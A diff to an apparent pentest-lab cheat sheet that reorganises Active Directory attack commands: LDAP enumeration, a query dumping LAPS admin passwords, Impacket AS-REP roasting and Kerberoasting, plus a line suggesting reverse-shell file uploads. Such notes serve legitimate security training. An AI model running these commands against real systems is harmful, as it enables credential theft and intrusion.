@@ -59,14 +59,6 @@ rpc ports:
 - `rpcclient -U '' -N 192.168.241.175` and input"enumdomusers"
 
 
-389/tcp LDAP
-- `ldapsearch -H ldap://192.168.241.122  -x -s base namingcontexts `
-- `ldapsearch -H ldap://192.168.241.122 -x -b"DC=hutch,DC=offsec"`
-- `ldapsearch -x -H ldap://192.168.241.122 -D 'hutch\username' -w 'password' -b 'dc=hutch,dc=offsec' "(ms-MCS-AdmPwd=*)" ms-MCS-AdmPwd`
-
-For AD host
-- `GetNPUsers.py DC1.DC2/ -dc-ip $IP`
-
 After login to SMB or FTP
 - try upload a reverse file 
 -  we can also upload files with the same file name as we've known and see if we can get reverse shell from the target
@@ -127,9 +119,15 @@ or  when you don't have user info
 
 
 ## case: AD set
-Try
+
+### 389/tcp LDAP
+- `ldapsearch -H ldap://192.168.241.122  -x -s base namingcontexts `
+- `ldapsearch -H ldap://192.168.241.122 -x -b"DC=hutch,DC=offsec"`
+- `ldapsearch -x -H ldap://192.168.241.122 -D 'hutch\username' -w 'password' -b 'dc=hutch,dc=offsec' "(ms-MCS-AdmPwd=*)" ms-MCS-AdmPwd`
 
 ```
+ GetNPUsers.py DC1.DC2/ -dc-ip $IP
+
  impacket-GetUserSPNs -request -dc-ip <domain url or ip> <domain host name>   (as anonymouse user request)
  e.g. GetNPUsers.py htb.local/ -dc-ip forest.htb -request
 
